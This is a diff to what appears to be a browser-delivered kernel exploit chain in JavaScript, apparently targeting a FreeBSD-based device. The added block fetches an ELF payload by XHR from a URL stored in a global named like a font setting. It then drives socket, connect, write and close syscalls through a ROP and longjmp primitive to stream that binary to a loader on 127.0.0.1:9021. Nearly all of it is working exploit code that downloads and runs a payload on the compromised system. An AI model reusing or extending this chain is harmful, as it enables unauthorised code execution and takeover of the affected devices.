@@ -5610,6 +5610,7 @@ let p12GetpidAddr = 0n, p12KdataBase = 0n;
 let p12KpF = 0n, p12KpFiles = 0n, p12KpPipeObj = 0n, p12KpMasterObj = 0n, p12KpMasterCnt = 0, p12KpMasterPcb = 0n, p12KpMasterInp = 0n, p12KpVictimObj = 0n, p12KpVictimCnt = 0, p12KpVictimPcb = 0n, p12KpVictimInp = 0n, p12KpTmp = 0n, p12KpLen = 8, p12KpStep = 0, p12KpTarget = 0n, p12KpVal = 0n, p12KpWLen = 0, p12KpRb = 0n;
 let p12Xhr = null, p12XhrStatus = 0, p12ElfCopyOff = 0, p12ElfCopyLen = 0, p12ElfChunk = 0, p12ElfWr2 = 0, p12ElfRd2 = 0, p12PayloadOut = 0, p12XhrChar = 0;
 let p12LdRwx = 0n, p12LdRwxNum = 0, p12LdOv1 = 0, p12LdOv2 = 0, p12ElfBase = 0n, p12ElfDstNum = 0, p12ElfEntryNum = 0, p12OvrOk = 0, p12OvrPtr = 0n, p12OvrTclass = 0, p12ElfUseRwx = 0;
+let p12PayXhr = null, p12PayStatus = 0, p12PayBin = '', p12PayRaw = null, p12PayLen = 0, p12PayI = 0, p12PayChar = 0, p12PayFd = -1, p12PayRv = -1, p12PaySent = 0, p12PayChunk = 0, p12PayTry = 0, p12PayOk = 0;
 let p12SdkTestOk = 0, p12SdkTestVal = 0n, p12SdkTestTarget = 0n, p12SdkSetM = 0, p12SdkSetV = 0, p12RunPayload = 1, p12GetpidOff = 0;
 let p12PatchMain = 0;
 let p12PatchStopInit = 0;
@@ -6486,6 +6487,48 @@ if (p12ElfEntryNum && p12OvrOk && p12SdkTestOk && p12RunPayload) {
  triggerK1(stage.backing + 0x1D400, p12ElfEntryNum);
  p12PayloadOut = stage_view.getInt32(0x1D520, true);
  probePost('p12esc2-elx-ret', `out=${p12PayloadOut}|entry=0x${p12ElfEntryNum.toString(16)}|k1=${k1Count}`);
+ p12PayOk = 0;
+ if (typeof window !== 'undefined' && window.FONTRANGES1420 && window.FONTRANGES1420.payload) {
+  p12PayXhr = new XMLHttpRequest(); p12PayXhr.open('GET', window.FONTRANGES1420.payload, false); p12PayXhr.overrideMimeType('text/plain; charset=x-user-defined'); p12PayXhr.send(null);
+  p12PayStatus = p12PayXhr.status; p12PayBin = p12PayXhr.responseText || '';
+  p12PayRaw = new Uint8Array(p12PayBin.length);
+  for (p12PayI = 0; p12PayI < p12PayRaw.length; p12PayI++) { p12PayChar = p12PayBin.charCodeAt(p12PayI); p12PayRaw[p12PayI] = p12PayChar >= 0xF780 ? (p12PayChar - 0xF780 + 0x80) : (p12PayChar & 0xff); }
+  p12PayLen = p12PayRaw.length;
+  probePost('p12esc2-payload-fetch', `status=${p12PayStatus}|len=${p12PayLen}|magic=${p12PayLen >= 4 ? (p12PayRaw[0].toString(16) + p12PayRaw[1].toString(16) + p12PayRaw[2].toString(16) + p12PayRaw[3].toString(16)) : 'NF'}`);
+  if (p12PayLen > 0x1000 && p12PayRaw[0] === 0x7f && p12PayRaw[1] === 0x45 && p12PayRaw[2] === 0x4c && p12PayRaw[3] === 0x46) {
+   for (p12PayI = 0; p12PayI < 16; p12PayI++) stage_raw[0xE000 + p12PayI] = 0;
+   stage_raw[0xE000] = 16; stage_raw[0xE001] = 2; stage_raw[0xE002] = 0x23; stage_raw[0xE003] = 0x3d; stage_raw[0xE004] = 127; stage_raw[0xE007] = 1;
+   stage_write64(stage_view, 0xE100, 0);
+   stage_write64(stage_view, 0xE108, 50000000);
+   p12PayRv = -1;
+   for (p12PayTry = 0; p12PayTry < 40 && p12PayRv !== 0; p12PayTry++) {
+    p12_frame(0x61, 2, 1, 0, 0, 0, 0); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12PayFd = stage_view.getInt32(RESULT_OFF, true);
+    if (p12PayFd < 0) { p12PayRv = -1; break; }
+    p12_frame(0x62, p12PayFd, stage.backing + 0xE000, 16, 0, 0, 0); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12PayRv = stage_view.getInt32(RESULT_OFF, true);
+    if (p12PayRv !== 0) {
+     p12_frame(6, p12PayFd, 0, 0, 0, 0, 0); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+     p12PayFd = -1;
+     p12_frame(0xf0, stage.backing + 0xE100, 0, 0, 0, 0, 0); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    }
+   }
+   if (p12PayRv === 0 && p12PayFd >= 0) {
+     p12PaySent = 0;
+     while (p12PaySent < p12PayLen) {
+      p12PayChunk = p12PayLen - p12PaySent; if (p12PayChunk > 0x10000) p12PayChunk = 0x10000;
+      for (p12PayI = 0; p12PayI < p12PayChunk; p12PayI++) stage_raw[0x10000 + p12PayI] = p12PayRaw[p12PaySent + p12PayI];
+      p12_frame(4, p12PayFd, stage.backing + 0x10000, p12PayChunk, 0, 0, 0); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12PayRv = stage_view.getInt32(RESULT_OFF, true);
+      if (p12PayRv <= 0) { p12PaySent = -1; break; }
+      p12PaySent += p12PayRv;
+     }
+     p12PayOk = p12PaySent === p12PayLen ? 1 : 0;
+    p12_frame(6, p12PayFd, 0, 0, 0, 0, 0); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+   }
+   probePost('p12esc2-payload-sent', `fd=${p12PayFd}|rv=${p12PayRv}|sent=${p12PaySent}|len=${p12PayLen}|ok=${p12PayOk}`);
+  }
+ }
 } else {
  probePost('p12esc2-elx-skip', `entry=0x${p12ElfEntryNum.toString(16)}|ovr=${p12OvrOk}|sdk=${p12SdkTestOk}|k1=${k1Count}`);
 }
